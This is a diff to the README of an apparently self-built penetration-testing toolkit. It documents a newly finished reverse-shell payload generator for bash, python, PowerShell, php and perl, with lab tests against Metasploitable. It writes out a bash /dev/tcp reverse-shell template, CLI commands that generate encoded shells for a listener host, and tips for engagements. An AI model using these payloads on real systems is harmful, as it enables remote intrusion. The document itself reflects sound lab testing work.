@@ -22,7 +22,7 @@ Each phase is a standalone module that can also run independently via the CLI.
 | 2     | Port Scanner               | ✅ Done |
 | 3     | Vulnerability Detector     | ✅ Done |
 | 3.5   | Endpoint Discovery         | ✅ Done (see limitations below) |
-| 4     | Payload Generator          | ⬜ Not started |
+| 4     | Payload Generator          | ✅ Done |
 | 5     | Report Generator           | ⬜ Not started |
 | 6     | Integration & polish       | ⬜ Not started |
 
@@ -117,6 +117,37 @@ python3 main.py discover --target "http://127.0.0.1/dvwa/" --cookie "PHPSESSID=x
 
 `urljoin()` treats the last path segment of a URL without a trailing slash as a filename, not a directory — `urljoin('http://host/dvwa', 'login.php')` silently drops `dvwa` entirely, producing `http://host/login.php`. This corrupted every discovered endpoint's URL when `--target` was passed without a trailing slash. Fixed by normalizing any URL used as a join-base to end in `/` unless its last segment genuinely looks like a file (contains a `.`). Confirmed via a mock site reproducing DVWA's exact path shape before and after the fix.
 
+## Phase 4 -- Payload Generator
+
+- **5 reverse shell languages**: bash, python, powershell, php, perl -- each built from a real reference implementation, not a wrapped library. Every payload takes `--lhost`/`--lport` and returns a ready-to-use string.
+- **Base64 encoding, language-aware**: `--encode base64` is not a single blind UTF-8 encode across all languages. PowerShell's `-EncodedCommand` flag expects the underlying string encoded as UTF-16LE *before* base64 -- PowerShell's internal string type is UTF-16LE (a .NET-ism), so feeding it UTF-8-encoded bytes causes every other byte to be misread as part of a 2-byte character, silently garbling the command. `encode_base64()` detects `language == "powershell"` and switches encoding accordingly; every other language uses plain UTF-8, since none of them go through `-EncodedCommand`. Confirmed correct by decoding the actual output and checking for the interleaved null bytes UTF-16LE produces, not just "it ran without an error."
+- **`--output` flag**: optionally saves the generated payload to a file instead of printing to stdout. Composes cleanly with `--encode`.
+
+### Real-world validation
+
+Every language was tested against a real listener, not just checked for correct-looking syntax:
+
+```
++------------+-----------------------------------+-------------------------------------------------+
+| Language | Target | Result |
++------------+-----------------------------------+-------------------------------------------------+
+| bash | localhost | confirmed -- live shell caught |
+| python | localhost | confirmed -- live shell caught |
+| php | Metasploitable 2 (host-only net) | confirmed -- live shell caught |
+| perl | Metasploitable 2 (host-only net) | confirmed -- live shell caught |
+| powershell | -- | syntax-verified only, no Windows target in lab |
++------------+-----------------------------------+-------------------------------------------------+
+```
+
+
+php and perl were deliberately tested against Metasploitable rather than localhost, to prove the payloads work across a real network hop and against a genuinely different OS/interpreter build, not just loopback on the dev machine.
+
+### A real portability bug found during testing (not in the tool -- in how reverse shells get invoked)
+
+The bash payload (`bash -i >& /dev/tcp/{lhost}/{lport} 0>&1`) failed with `zsh: no such file or directory: /dev/tcp/...` when pasted directly into a zsh shell -- which matters because **Kali defaults root to zsh**, not bash. `/dev/tcp` net redirection is a bash-specific feature; zsh parses the `>&` redirect itself before `bash -i` ever gets a chance to run, so the payload dies before it even reaches bash.
+
+This isn't a bug in the payload -- the generated string is correct bash syntax. It's a reminder that a generated reverse shell has to be launched *from* a bash process, not just *contain* bash syntax. Fixed for testing by wrapping the payload as `bash -c '...'` (or simply running `bash` first, then pasting the payload inside that subshell). Worth remembering during real engagements too: if a target's default shell isn't bash, a `/dev/tcp`-based payload will silently fail with no obvious clue why, even though `/bin/bash` is present on the system.
+
 ## Usage
 
 ```bash
@@ -143,8 +174,11 @@ python3 main.py vuln --target "http://localhost/dvwa/vulnerabilities/sqli/" --pa
 python3 main.py vuln --profile profiles/dvwa_example.json --check-creds
 python3 main.py vuln --target "http://localhost/dvwa/login.php" --param unused --check-creds
 
-# Payload generation (Phase 4, not yet implemented)
+# Payload generation
 python3 main.py payload --type reverse_shell --lhost 10.0.0.5 --lport 4444 --lang python
+
+# Payload generation, base64-encoded and saved to a file
+python3 main.py payload --type reverse_shell --lhost 10.0.0.5 --lport 4444 --lang powershell --encode base64 --output shell.txt
 
 # Report generation (Phase 5, not yet implemented)
 python3 main.py report --target example.com
